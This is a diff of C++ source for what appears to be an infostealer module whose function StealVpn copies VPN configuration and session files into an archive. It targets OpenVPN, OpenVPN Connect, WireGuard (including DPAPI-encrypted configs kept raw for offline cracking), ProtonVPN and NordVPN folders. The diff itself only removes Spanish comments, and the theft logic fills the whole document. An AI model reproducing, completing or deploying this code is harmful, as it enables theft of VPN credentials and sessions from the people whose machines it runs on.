@@ -1,4 +1,4 @@
-#include "vpn.h"
+﻿#include "vpn.h"
 #include "../utils/str.h"
 #include <windows.h>
 #include <filesystem>
@@ -104,7 +104,7 @@ static void VAddFile(VCtx& c, const std::string& full, const std::string& rel) {
     VAddBuf(c, rel, (const uint8_t*)b.data(), b.size());
 }
 
-// Extrae lineas "remote host [port]" de un .ovpn para el preview
+
 static void VParseOvpn(VCtx& c, const std::string& tag, const std::vector<uint8_t>& data) {
     size_t n = data.size() > 256 * 1024 ? 256 * 1024 : data.size();
     bool text = true;
@@ -121,7 +121,7 @@ static void VParseOvpn(VCtx& c, const std::string& tag, const std::vector<uint8_
         std::string low = VLower(ln);
         if (low.rfind("remote ", 0) == 0) {
             std::string rest = VTrim(ln.substr(7));
-            // quita comentarios inline
+
             size_t h = rest.find('#');
             if (h != std::string::npos) rest = VTrim(rest.substr(0, h));
             VProfile(c, tag + ": remote " + VClean(rest));
@@ -130,7 +130,7 @@ static void VParseOvpn(VCtx& c, const std::string& tag, const std::vector<uint8_
     }
 }
 
-// Copia un directorio filtrando por extensiones ("" = todas), maxFiles ficheros
+
 static void VDir(VCtx& c, const std::string& dir, const std::string& zipPre,
                  bool recursive, int maxFiles, const char** exts, int nexts,
                  const std::string& tag) {
@@ -147,7 +147,7 @@ static void VDir(VCtx& c, const std::string& dir, const std::string& zipPre,
         if (nexts > 0) {
             bool ok = false;
             for (int k = 0; k < nexts; k++) if (ext == exts[k]) { ok = true; break; }
-            // .conf.dpapi tiene extension ".dpapi": aceptarlo si se pide .conf o .dpapi
+
             if (!ok && ext == ".dpapi") {
                 std::string full = VLower(fn);
                 if (full.size() >= 5 && full.compare(full.size() - 5, 5, ".dpapi") == 0)
@@ -209,7 +209,7 @@ VpnOut StealVpn() {
         std::string prog = VEnv(L"ProgramFiles");
         static const char* kCfg[] = {".ovpn", ".conf", ".json", ".config", ".dat", ".dpapi", ".ini", ".xml"};
 
-        // OpenVPN
+
         if (!home.empty()) VDir(c, home + "\\OpenVPN\\config", "VPN/OpenVPN-User", false, 16, kCfg, 8, "OpenVPN");
         if (!appdata.empty()) {
             VDir(c, appdata + "\\OpenVPN Connect\\profiles", "VPN/OpenVPN-Connect", false, 16, kCfg, 8, "OpenVPN");
@@ -217,12 +217,12 @@ VpnOut StealVpn() {
         }
         if (!prog.empty()) VDir(c, prog + "\\OpenVPN\\config", "VPN/OpenVPN-Prog", false, 16, kCfg, 8, "OpenVPN");
 
-        // WireGuard (los .conf.dpapi van cifrados DPAPI, se guardan raw para offline)
+
         if (!local.empty()) VDir(c, local + "\\WireGuard\\Data\\Configurations", "VPN/WireGuard", false, 16, kCfg, 8, "WireGuard");
         if (!appdata.empty()) VDir(c, appdata + "\\WireGuard", "VPN/WireGuard-App", false, 8, kCfg, 8, "WireGuard");
         if (!prog.empty()) VDir(c, prog + "\\WireGuard\\Data\\Configurations", "VPN/WireGuard-Prog", false, 16, kCfg, 8, "WireGuard");
 
-        // ProtonVPN / NordVPN / Mullvad / Surfshark / otros (jsons con sesiones)
+
         if (!local.empty()) {
             VDir(c, local + "\\ProtonVPN", "VPN/ProtonVPN", false, 8, kCfg, 8, "ProtonVPN");
             VDir(c, local + "\\NordVPN", "VPN/NordVPN", true, 8, kCfg, 8, "NordVPN");
